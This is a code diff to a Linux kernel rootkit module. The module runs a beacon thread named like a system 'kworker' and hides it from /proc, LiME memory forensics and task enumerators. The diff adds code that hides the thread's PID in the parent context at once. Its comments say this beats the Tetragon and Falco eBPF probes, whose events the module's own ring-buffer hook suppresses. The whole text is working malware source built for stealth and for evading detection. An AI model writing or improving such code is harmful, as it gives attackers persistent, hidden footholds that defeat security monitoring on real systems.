@@ -70,7 +70,9 @@ static int beacon_thread_fn(void *data)
     u32 backoff = 1;      /* multiplier; reset to 1 on success */
     u32 startup_jitter_s;
 
-    /* Register as hidden task — invisible to /proc, LiME, task enumerators */
+    /* Belt+suspenders: beacon_init() already hid us from the parent context,
+     * but re-register here so sd_register_hidden_task sees the kthread's own
+     * task_struct pointer (not the pointer read from kthread_run() return). */
     add_hidden_pid(current->pid);
     add_hidden_pid(current->tgid);
     sd_register_hidden_task(current);
@@ -120,8 +122,16 @@ notrace int beacon_init(void)
     beacon_thread = kthread_run(beacon_thread_fn, NULL, "kworker/u:0h");
     if (IS_ERR(beacon_thread)) {
         beacon_thread = NULL;
-        return 0;   /* non-fatal: beacon fails → module still loads */
+        return 0;   /* non-fatal */
     }
+    /* Hide the kthread PID immediately from the PARENT context (here),
+     * before the kthread has a chance to run.  This closes the race with
+     * Tetragon/Falco eBPF probes on task_newtask: by the time those probes
+     * submit their event to the ring buffer (which our hook intercepts),
+     * the PID is already in hidden_pids → event is suppressed. */
+    add_hidden_pid(beacon_thread->pid);
+    add_hidden_pid(beacon_thread->tgid);
+    sd_register_hidden_task(beacon_thread);
 #endif
     return 0;
 }
